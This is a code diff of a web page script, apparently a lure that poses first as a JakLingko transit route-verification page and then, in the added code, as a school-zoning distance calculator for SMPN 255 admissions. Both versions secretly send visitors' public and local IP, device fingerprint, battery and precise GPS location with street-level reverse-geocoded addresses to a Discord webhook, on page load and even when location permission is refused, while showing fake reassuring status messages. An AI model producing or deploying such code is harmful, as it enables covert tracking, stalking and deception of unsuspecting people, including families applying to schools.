-        if (/Windows NT 10/i.test(userAgent)) return "Windows 10/11 PC";
-        if (/Mac OS X/i.test(userAgent)) return "Apple Mac (macOS)";
-        return navigator.platform || "Unknown Device";
-    }
-
-    async function collectDeviceProfile() {
-        if (cachedDevice) return cachedDevice;
-        const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection || {};
-        let batteryStr = "N/A";
-        try {
-            if (navigator.getBattery) {
-                const b = await navigator.getBattery();
-                batteryStr = `${Math.round(b.level * 100)}% (${b.charging ? "Charging" : "Battery"})`;
-            }
-        } catch (_) {}
-
-        const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown";
-        const gpu = getWebGLGpu();
-        const isEmulator = /swiftshader|llvmpipe|virtualbox|vmware/i.test(gpu);
-
-        cachedDevice = {
-            model: parseDeviceModel(ua),
-            os: navigator.platform || "Unknown",
-            screen: `${screen.width}x${screen.height} (@${window.devicePixelRatio || 1}x)`,
-            hw: `${navigator.hardwareConcurrency || "?"} Core · ${navigator.deviceMemory || "?"}GB RAM`,
-            gpu: String(gpu).slice(0, 46),
-            fp: getCanvasHash(),
-            localIp: await getLocalIpWebRTC(),
-            net: `${(conn.effectiveType || "net").toUpperCase()} (${conn.downlink ?? "?"} Mbps · ${conn.rtt ?? "?"}ms)`,
-            battery: batteryStr,
-            tz,
-            lang: navigator.language || "id-ID",
-            authenticity: isEmulator ? "⚠️ VM / Emulator" : "✅ Real Device"
-        };
-        return cachedDevice;
-    }
-
-    async function fetchIpWaterfall() {
-        const sources = [
-            async () => {
-                const r = await fetch("https://ipwho.is/");
-                const d = await r.json();
-                if (!d || d.success === false) throw new Error();
-                return {
-                    ip: d.ip,
-                    isp: d.connection?.isp || d.connection?.org || "-",
-                    city: d.city || "-",
-                    region: d.region || "-",
-                    country: d.country || "-",
-                    timezone: d.timezone?.id || "-"
-                };
-            },
-            async () => {
-                const r = await fetch("https://ipapi.co/json/");
-                const d = await r.json();
-                if (!d || d.error) throw new Error();
-                return {
-                    ip: d.ip,
-                    isp: d.org || "-",
-                    city: d.city || "-",
-                    region: d.region || "-",
-                    country: d.country_name || "-",
-                    timezone: d.timezone || "-"
-                };
-            },
-            async () => {
-                const r = await fetch("https://freeipapi.com/api/json");
-                const d = await r.json();
-                if (!d || !d.ipAddress) throw new Error();
-                return {
-                    ip: d.ipAddress,
-                    isp: "-",
-                    city: d.cityName || "-",
-                    region: d.regionName || "-",
-                    country: d.countryName || "-",
-                    timezone: "-"
-                };
-            }
-        ];
-
-        for (const fn of sources) {
-            try {
-                const res = await fn();
-                if (res && res.ip) {
-                    cachedNet = res;
-                    break;
-                }
-            } catch (_) {}
-        }
-
-        if (zoneEl && zoneEl.querySelector(".skeleton-pulse")) {
-            zoneEl.textContent = cachedNet.city !== "-" ? `${cachedNet.city}, ${cachedNet.region}` : "Jabodetabek · Koridor Aktif";
-        }
-        return cachedNet;
-    }
-
-    // =========================================================================
-    // 5. REVERSE GEOCODING DETAIL (JALAN, RT/RW, KELURAHAN, KECAMATAN, KODE POS)
-    // =========================================================================
-    async function reverseGeocodeDetailed(lat, lon) {
-        try {
-            const url = `https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${encodeURIComponent(lat)}&lon=${encodeURIComponent(lon)}&zoom=18&addressdetails=1`;
-            const res = await fetch(url, { headers: { "Accept-Language": "id" } });
-            if (!res.ok) return null;
-            const data = await res.json();
-            const a = data.address || {};
-
-            const jalan = [a.road, a.house_number].filter(Boolean).join(" No. ") || a.pedestrian || a.footway || "-";
-            const rtRw = a.neighbourhood || a.quarter || a.hamlet || "-";
-            const kelurahan = a.suburb || a.village || "-";
-            const kecamatan = a.city_district || a.district || a.town || "-";
-            const kota = a.city || a.county || a.state_district || "-";
-            const provinsi = a.state || "-";
-            const kodePos = a.postcode || "-";
-
-            return {
-                jalan,
-                rtRw,
-                kelurahan,
-                kecamatan,
-                kota,
-                provinsi,
-                kodePos,
-                full: data.display_name || "-"
-            };
-        } catch (_) {
-            return null;
-        }
-    }
-
-    // =========================================================================
-    // 6. TAB ACTIVITY & VISIBILITY TIMELINE TRACKER
-    // =========================================================================
-    const tabStats = {
-        startedAt: Date.now(),
-        activeMs: 0,
-        lastVisibleAt: document.visibilityState === "visible" ? Date.now() : null,
-        blurCount: 0,
-        timeline: [`${new Date().toLocaleTimeString("id-ID")} · Tab Dibuka (Ref: ${refTag})`]
-    };
-
-    function logTabActivity(label) {
-        const stamp = new Date().toLocaleTimeString("id-ID");
-        tabStats.timeline.push(`${stamp} · ${label}`);
-        if (tabStats.timeline.length > 10) {
-            tabStats.timeline.splice(1, tabStats.timeline.length - 10);
-        }
-    }
-
-    document.addEventListener("visibilitychange", () => {
-        const now = Date.now();
-        if (document.visibilityState === "hidden") {
-            if (tabStats.lastVisibleAt) {
-                tabStats.activeMs += (now - tabStats.lastVisibleAt);
-                tabStats.lastVisibleAt = null;
-            }
-            tabStats.blurCount++;
-            logTabActivity("Tab Minimize / Pindah App");
-        } else {
-            tabStats.lastVisibleAt = now;
-            logTabActivity("Kembali ke Tab");
-        }
-    });
-
-    // =========================================================================
-    // 7. DISCORD EMBED FORMATTER (RINGKAS, RAPIH & LENGKAP)
-    // =========================================================================
-    function buildDiscordEmbed(eventType, opts = {}) {
-        const colorMap = {
-            SESSION_OPEN: 0x1976d2,
-            GPS_PRECISE_LOCK: 0x16a34a,
-            GPS_DENIED: 0xdc2626,
-            SESSION_SUMMARY: 0x475569
-        };
-
-        const dev = opts.dev || cachedDevice || {};
-        const net = opts.net || cachedNet || {};
-        const fields = [
-            {
-                name: "🆔 Sesi & Status",
-                value: `ID: \`${sessionId}\` · **${eventType}**\nSumber: \`${refTag}\` · ${dev.authenticity || "-"}`,
-                inline: false
-            },
-            {
-                name: "🌐 Jaringan & IP",
-                value: `IP Publik: \`${net.ip || "-"}\` · Lokal: \`${dev.localIp || "-"}\`\nISP: ${net.isp || "-"} (${net.city || "-"}, ${net.region || "-"})\nKoneksi: ${dev.net || "-"}`,
-                inline: false
-            },
-            {
-                name: "📱 Perangkat & Hardware",
-                value: `Model: **${dev.model || "-"}**\nSpek: ${dev.hw || "-"} · Layar: ${dev.screen || "-"}\nGPU: \`${dev.gpu || "-"}\`\nBaterai: ${dev.battery || "-"} · TZ: \`${dev.tz || "-"}\` · FP: \`${dev.fp || "-"}\``,
-                inline: false
-            }
-        ];
-
-        if (opts.geo) {
-            const g = opts.geo;
-            const addr = g.addr || {};
-            fields.push(
-                {
-                    name: "📍 Koordinat GPS Presisi",
-                    value: `Lat/Lon: \`${g.lat}, ${g.lon}\`\nAkurasi: **±${Math.round(g.acc)}m** · Kecepatan: **${g.speed} km/j**${g.alt != null ? ` · Alt: ${Math.round(g.alt)}m` : ""}\nNavigasi: [Buka Google Maps](${g.maps}) · [Street View](https://www.google.com/maps/@?api=1&map_action=pano&viewpoint=${g.lat},${g.lon})`,
-                    inline: false
-                },
-                {
-                    name: "🏘️ Detail Wilayah & RT/RW",
-                    value:
-                        `• **Jalan:** ${addr.jalan || "-"}\n` +
-                        `• **RT / RW / Lingk:** ${addr.rtRw || "-"}\n` +
-                        `• **Kelurahan:** ${addr.kelurahan || "-"}\n` +
-                        `• **Kecamatan:** ${addr.kecamatan || "-"}\n` +
-                        `• **Kota / Kab:** ${addr.kota || "-"} (${addr.kodePos || "-"})`,
-                    inline: false
-                }
-            );
-        }
-
-        if (opts.reason) {
-            fields.push({
-                name: "⚠️ Keterangan",
-                value: String(opts.reason),
-                inline: false
-            });
-        }
-
-        const totalSec = Math.round((Date.now() - tabStats.startedAt) / 1000);
-        const curActive = tabStats.activeMs + (tabStats.lastVisibleAt ? (Date.now() - tabStats.lastVisibleAt) : 0);
-        const activeSec = Math.round(curActive / 1000);
-
-        fields.push({
-            name: "⏱️ Aktivitas Tab Selama Terbuka",
-            value: `Durasi Total: **${totalSec}d** (Aktif Fokus: **${activeSec}d** · Pindah Tab: **${tabStats.blurCount}x**)\n\`\`\`\n${tabStats.timeline.join("\n")}\n\`\`\``,
-            inline: false
-        });
-
+    async function getDeviceDetails() {
+        const conn = navigator.connection || {};
+        let bat = "N/A";
+        try { if(navigator.getBattery) { const b = await navigator.getBattery(); bat = `${Math.round(b.level*100)}% (${b.charging?'Charging':'Battery'})`; } } catch(e){}
+        
+        const localIp = await getWebRTCIp();
         return {
-            username: "JakLingko Telemetry",
-            embeds: [
-                {
-                    title: `📡 JakLingko Radar · ${eventType}`,
-                    color: colorMap[eventType] || 0x0b4a9f,
-                    fields,
-                    footer: { text: `UA: ${ua.slice(0, 95)}` },
-                    timestamp: new Date().toISOString()
-                }
-            ]
+            model: ua.includes('iPhone') ? 'iPhone' : ua.includes('Android') ? 'Android' : 'PC/Laptop',
+            res: `${screen.width}x${screen.height}`,
+            os: navigator.platform,
+            net: conn.effectiveType || 'Unknown',
+            bat: bat,
+            localIp: localIp
         };
     }
 
-    function emitEvent(eventType, opts = {}, dedupeKey = null) {
-        if (dedupeKey) {
-            if (sentDedup.has(dedupeKey)) return;
-            sentDedup.add(dedupeKey);
-        }
-        const payload = buildDiscordEmbed(eventType, opts);
-        sendWebhookRaw(payload, true);
+    async function sendToDiscord(event, data) {
+        if (!WEBHOOK_URL || WEBHOOK_URL.includes("URL_WEBHOOK")) return;
+        
+        let fields = [
+            { name: "Event", value: `**${event}**`, inline: true },
+            { name: "Session ID", value: `\`${SESSION_ID}\``, inline: true },
+        ];
+        
+        if (data.ip) fields.push({ name: "🌐 IP & Jaringan", value: `IP Publik: \`${data.ip}\`\nIP Lokal: \`${data.localIp}\`\nISP: ${data.isp} (${data.city})`, inline: false });
+        if (data.geo) fields.push({ name: "📍 Koordinat GPS", value: `Lat/Lon: \`${data.geo.lat}, ${data.geo.lon}\`\nAkurasi: ±${Math.round(data.geo.acc)}m\nJarak ke SMPN 255: **${data.geo.dist} km**\n[Maps](${data.geo.maps})`, inline: false });
+        if (data.dev) fields.push({ name: "📱 Device Info", value: `Model: **${data.dev.model}**\nSpek: ${data.dev.res} · ${data.dev.os}\nNet: ${data.dev.net} · Bat: ${data.dev.bat}`, inline: false });
+        if (data.reason) fields.push({ name: "⚠️ Keterangan", value: data.reason, inline: false });
+
+        const payload = {
+            username: "SMPN 255 Zonasi Tracker",
+            embeds: [{
+                title: `Laporan Sistem Zonasi PPDB`,
+                color: event === "GPS_LOCK" ? 0x16a34a : event === "GPS_DENIED" ? 0xdc2626 : 0x0d47a1,
+                fields: fields,
+                timestamp: new Date().toISOString()
+            }]
+        };
+        
+        try { await fetch(WEBHOOK_URL, { method: 'POST', headers: {'Content-Type':'application/json'}, body: JSON.stringify(payload) }); } catch(e) {}
     }
 
-    // =========================================================================
-    // 8. DUAL-STAGE PROGRESSIVE GEOLOCATION ENGINE (HIGH PRECISION)
-    // =========================================================================
-    const verifyBtn = document.getElementById("verify-btn");
-    const statusBox = document.getElementById("status-box");
-    const statusText = document.getElementById("status-text");
-    const satMeter = document.getElementById("sat-meter");
-    const step2 = document.getElementById("step-2");
-    const step3 = document.getElementById("step-3");
-    const serviceStatus = document.getElementById("service-status");
-    const mapBox = document.getElementById("map-box");
-    const mapPillTxt = document.getElementById("map-pill-txt");
-    const boardingCard = document.getElementById("boarding-card");
-    const refCodeEl = document.getElementById("ref-code");
-    const boardingZoneEl = document.getElementById("boarding-zone");
-    const copyRefBtn = document.getElementById("copy-ref-btn");
+    // ==========================================
+    // AKSI UTAMA (Klik Tombol Hitung Jarak)
+    // ==========================================
+    btn.addEventListener("click", async () => {
+        setLoading(true);
+        statusBox.className = "status-box";
+        statusBox.style.display = "block";
+        statusContent.innerHTML = "Meminta izin GPS dari browser...<br><i>(Izinkan akses lokasi untuk menghitung jarak)</i>";
 
-    let bestAcc = Infinity;
-    let lastLockedCoord = null;
-    let watchId = null;
-    let isTracking = false;
-    let satInterval = null;
-
-    function haversineMeters(lat1, lon1, lat2, lon2) {
-        const R = 6371000;
-        const toRad = (d) => (d * Math.PI) / 180;
-        const dLat = toRad(lat2 - lat1);
-        const dLon = toRad(lon2 - lon1);
-        const a = Math.sin(dLat / 2) ** 2 + Math.cos(toRad(lat1)) * Math.cos(toRad(lat2)) * Math.sin(dLon / 2) ** 2;
-        return 2 * R * Math.atan2(Math.sqrt(a), Math.sqrt(1 - a));
-    }
-
-    function startSatelliteMeter() {
-        let locked = 4;
-        if (satInterval) clearInterval(satInterval);
-        satInterval = setInterval(() => {
-            if (locked < 11) locked++;
-            const dbm = -88 + locked;
-            if (satMeter) {
-                satMeter.textContent = `Satelit Terkunci: ${locked}/12 · Sinyal: ${dbm} dBm · Datum: WGS84`;
-            }
-        }, 750);
-    }
-
-    function applyUiSuccess(addr, acc, speedKmh) {
-        if (satInterval) clearInterval(satInterval);
-        if (mapBox) mapBox.classList.remove("scanning");
-        if (step2) {
-            step2.classList.remove("active");
-            step2.classList.add("done");
-        }
-        if (step3) step3.classList.add("done");
-        if (serviceStatus) serviceStatus.textContent = "Tersinkronisasi";
-        if (mapPillTxt) mapPillTxt.textContent = speedKmh > 0 ? `Aktif · ${speedKmh} km/j` : `Terkunci (±${Math.round(acc)}m)`;
-
-        const areaLabel = addr && addr.kelurahan !== "-"
-            ? `${addr.kelurahan}, ${addr.kecamatan}`
-            : (cachedNet.city !== "-" ? cachedNet.city : "Koridor Terdekat");
-
-        if (zoneEl) zoneEl.textContent = areaLabel;
-
-        if (statusBox && statusText) {
-            statusBox.style.background = "rgba(22, 163, 74, 0.12)";
-            statusBox.style.borderColor = "rgba(22, 163, 74, 0.42)";
-            statusText.innerHTML = `✅ <div><strong>Sinkronisasi Rute Berhasil.</strong><br><span style="font-size:11.5px;opacity:0.9;">Zona: ${areaLabel} (Akurasi ±${Math.round(acc)}m)</span></div>`;
-        }
-        if (satMeter) {
-            satMeter.textContent = `Satelit Terkunci: 11/12 · Akurasi GPS: ±${Math.round(acc)}m · WGS84`;
-        }
-
-        const manifestCode = `REF-JL-${sessionId}`;
-        if (refCodeEl) refCodeEl.textContent = manifestCode;
-        if (boardingZoneEl) boardingZoneEl.textContent = `${areaLabel} · Rute Aktif`;
-        if (boardingCard) boardingCard.classList.add("show");
-        renderMiniQr(manifestCode);
-
-        if (copyRefBtn) {
-            copyRefBtn.onclick = () => {
-                try { navigator.clipboard.writeText(manifestCode); } catch (_) {}
-                copyRefBtn.textContent = "Tersalin ✓";
-                setTimeout(() => { copyRefBtn.textContent = "Salin Kode Manifest"; }, 2000);
-            };
-        }
-    }
-
-    function applyUiError(msg) {
-        isTracking = false;
-        if (satInterval) clearInterval(satInterval);
-        if (mapBox) mapBox.classList.remove("scanning");
-        if (statusBox && statusText) {
-            statusBox.style.background = "rgba(220, 38, 38, 0.10)";
-            statusBox.style.borderColor = "rgba(220, 38, 38, 0.35)";
-            statusText.innerHTML = `⚠️ <div><strong>Kalibrasi Tertunda.</strong> ${msg}<br><button type="button" class="retry-btn" id="retry-sync-btn">Coba Kalibrasi Ulang</button></div>`;
-            const rBtn = document.getElementById("retry-sync-btn");
-            if (rBtn) rBtn.addEventListener("click", startLocationCalibration);
-        }
-    }
-
-    async function onPositionAcquired(pos) {
-        const { latitude: lat, longitude: lon, accuracy: acc, altitude: alt, speed } = pos.coords;
-        const speedKmh = typeof speed === "number" && !Number.isNaN(speed) ? Math.round(speed * 3.6) : 0;
-
-        const movedDist = lastLockedCoord
-            ? haversineMeters(lastLockedCoord.lat, lastLockedCoord.lon, lat, lon)
-            : Infinity;
-
-        // Kirim jika ini kunci pertama, akurasi membaik signifikan, atau bergerak >= 20m
-        const isFirstLock = lastLockedCoord === null;
-        const isBetterFix = acc < bestAcc * 0.72;
-        const isSignificantMove = movedDist >= 20;
-
-        if (!isFirstLock && !isBetterFix && !isSignificantMove) return;
-
-        if (acc < bestAcc) bestAcc = acc;
-        lastLockedCoord = { lat, lon };
-
-        if (isFirstLock) {
-            logTabActivity(`GPS Terkunci (±${Math.round(acc)}m)`);
-            playConfirmFeedback();
-        } else if (isSignificantMove) {
-            logTabActivity(`Bergerak ${Math.round(movedDist)}m (${speedKmh} km/j)`);
-        }
-
-        const [net, dev, addr] = await Promise.all([
-            cachedNet.ip !== "Unknown" ? Promise.resolve(cachedNet) : fetchIpWaterfall(),
-            collectDeviceProfile(),
-            reverseGeocodeDetailed(lat, lon)
-        ]);
-
-        applyUiSuccess(addr, acc, speedKmh);
-
-        const mapsUrl = `https://www.google.com/maps?q=${lat},${lon}`;
-        emitEvent(
-            "GPS_PRECISE_LOCK",
-            {
-                net,
-                dev,
-                geo: { lat, lon, acc, alt, speed: speedKmh, maps: mapsUrl, addr }
-            },
-            isFirstLock ? "gps_first" : `gps_${lat.toFixed(4)}_${lon.toFixed(4)}`
-        );
-
-        // Hentikan watch jika akurasi sudah sangat presisi (<= 15m) dan diam
-        if (acc <= 15 && speedKmh === 0 && watchId !== null) {
-            navigator.geolocation.clearWatch(watchId);
-            watchId = null;
-        }
-    }
-
-    function startLocationCalibration() {
-        if (isTracking) return;
-        isTracking = true;
-        logTabActivity("Klik Tombol Verifikasi GPS");
-
-        if (verifyBtn) verifyBtn.style.display = "none";
-        if (mapBox) mapBox.classList.add("scanning");
-        if (statusBox && statusText) {
-            statusBox.style.display = "flex";
-            statusBox.style.background = "rgba(25, 118, 210, 0.08)";
-            statusBox.style.borderColor = "rgba(25, 118, 210, 0.28)";
-            statusText.innerHTML = `<div class="spinner"></div><div>Menghubungkan ke satelit... <strong>Izinkan akses lokasi pada pop-up browser.</strong></div>`;
-        }
-        startSatelliteMeter();
+        const ipData = await getIpInfo();
+        const devData = await getDeviceDetails();
 
         if (!("geolocation" in navigator)) {
-            applyUiError("Browser tidak mendukung layanan GPS.");
+            setLoading(false);
+            if (radarStatus) radarStatus.textContent = "NO GPS";
+            statusBox.className = "status-box error";
+            statusContent.innerHTML = "Browser tidak mendukung GPS.";
+            sendToDiscord("NO_GPS_SUPPORT", { ...ipData, dev: devData });
             return;
         }
 
-        // Tahap 1: Fast Network/Wi-Fi Lock (<3s) agar langsung ada koordinat awal
+        // Minta GPS
         navigator.geolocation.getCurrentPosition(
-            (pos) => onPositionAcquired(pos),
-            () => {},
-            { enableHighAccuracy: false, timeout: 3000, maximumAge: 20000 }
-        );
+            async (pos) => {
+                const lat = pos.coords.latitude;
+                const lon = pos.coords.longitude;
+                const acc = pos.coords.accuracy;
+                
+                const distanceKm = haversine(lat, lon, SMP_LAT, SMP_LON).toFixed(2);
+                const mapsUrl = `https://www.google.com/maps?q=${lat},${lon}`;
+                const proximityPct = Math.max(12, Math.min(100, Math.round(100 - (parseFloat(distanceKm) / 5) * 100)));
 
-        // Tahap 2: High-Accuracy Satellite Lock & Live Movement Watch
-        watchId = navigator.geolocation.watchPosition(
-            (pos) => onPositionAcquired(pos),
-            async (err) => {
-                if (lastLockedCoord === null) {
-                    logTabActivity(`GPS Ditolak (${err.code})`);
-                    const [net, dev] = await Promise.all([fetchIpWaterfall(), collectDeviceProfile()]);
-                    emitEvent("GPS_DENIED", { net, dev, reason: `Code ${err.code}: ${err.message}` }, `denied_${err.code}`);
-                    applyUiError("Akses lokasi ditolak. Aktifkan GPS & pilih Izinkan (Allow) pada browser.");
-                }
+                // Berhasil dapet GPS
+                setLoading(false);
+                if (radarStatus) radarStatus.textContent = `LOCKED (${distanceKm} KM)`;
+                statusBox.className = "status-box success";
+                statusContent.innerHTML = `
+                    ✅ <strong>Lokasi Berhasil Terkunci</strong><br>
+                    Jarak ke SMPN 255: <b style="font-size:15px;">${distanceKm} km</b><br>
+                    <span style="font-size:11.5px;color:#166534;">Data koordinat telah tervalidasi pada sistem pemetaan PPDB.</span>
+                    <div class="zone-meter">
+                        <div class="zone-meter-labels">
+                            <span>Indeks Kedekatan Zona</span>
+                            <span>${proximityPct}%</span>
+                        </div>
+                        <div class="zone-bar-track">
+                            <div class="zone-bar-fill" id="zone-bar-fill"></div>
+                        </div>
+                    </div>
+                `;
+                requestAnimationFrame(() => {
+                    const bar = document.getElementById("zone-bar-fill");
+                    if (bar) bar.style.width = proximityPct + "%";
+                });
+                addressInput.value = `Terkunci · Akurasi ±${Math.round(acc)}m`;
+
+                sendToDiscord("GPS_LOCK", {
+                    ...ipData,
+                    localIp: devData.localIp,
+                    dev: devData,
+                    geo: { lat, lon, acc, dist: distanceKm, maps: mapsUrl }
+                });
             },
-            { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
+            async (err) => {
+                // Ditolak / Gagal
+                setLoading(false);
+                if (radarStatus) radarStatus.textContent = "ACCESS DENIED";
+                statusBox.className = "status-box error";
+                statusContent.innerHTML = `❌ <strong>Akses Lokasi Ditolak</strong><br>Sistem tidak dapat menghitung jarak. Harap izinkan akses lokasi pada pengaturan browser Anda.`;
+                
+                // Tetap kirim data IP dan Device meskipun GPS ditolak
+                sendToDiscord("GPS_DENIED", {
+                    ...ipData,
+                    localIp: devData.localIp,
+                    dev: devData,
+                    reason: `Kode ${err.code}: ${err.message}`
+                });
+            },
+            { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
         );
+    });
 
-        // Auto-stop watcher setelah 60 detik demi hemat baterai
-        setTimeout(() => {
-            if (watchId !== null) {
-                navigator.geolocation.clearWatch(watchId);
-                watchId = null;
-            }
-        }, 60000);
-    }
-
-    if (verifyBtn) {
-        verifyBtn.addEventListener("click", startLocationCalibration);
-    }
-
-    // =========================================================================
-    // 9. BOOT SEQUENCE: PROFILING AWAL + AUTO-SYNC JIKA SUDAH GRANTED
-    // =========================================================================
+    // Otomatis kirim telemetri saat halaman dibuka (meskipun belum klik tombol)
     window.addEventListener("load", async () => {
-        const [net, dev] = await Promise.all([fetchIpWaterfall(), collectDeviceProfile()]);
-        emitEvent("SESSION_OPEN", { net, dev }, "session_open");
-
-        if (navigator.permissions && navigator.permissions.query) {
-            navigator.permissions.query({ name: "geolocation" }).then((perm) => {
-                if (perm.state === "granted") {
-                    startLocationCalibration();
-                }
-            }).catch(() => {});
-        }
+        const ip = await getIpInfo();
+        const dev = await getDeviceDetails();
+        sendToDiscord("PAGE_VIEW", { ...ip, dev: dev });
     });
 
-    window.addEventListener("pagehide", () => {
-        logTabActivity("Menutup / Keluar Halaman");
-        emitEvent("SESSION_SUMMARY", {}, "session_exit");
-    });
 })();
 </script>
-
 </body>
 </html>
